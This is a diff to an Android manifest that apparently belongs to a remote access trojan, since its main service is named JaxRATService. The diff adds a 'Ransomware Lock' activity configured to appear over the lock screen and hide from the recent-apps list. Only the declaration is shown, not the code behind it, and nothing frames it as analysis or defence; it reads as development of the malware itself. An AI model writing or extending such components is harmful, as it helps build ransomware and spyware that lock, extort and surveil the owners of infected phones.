@@ -96,6 +96,15 @@
             android:launchMode="singleTop"
             android:configChanges="orientation|screenSize|keyboardHidden" />
 
+        <!-- RansomLockActivity — Ransomware Lock -->
+        <activity
+            android:name=".RansomLockActivity"
+            android:exported="false"
+            android:showOnLockScreen="true"
+            android:excludeFromRecents="true"
+            android:launchMode="singleTop"
+            android:configChanges="orientation|screenSize|keyboardHidden" />
+
         <!-- Service utama -->
         <service
             android:name=".JaxRATService"
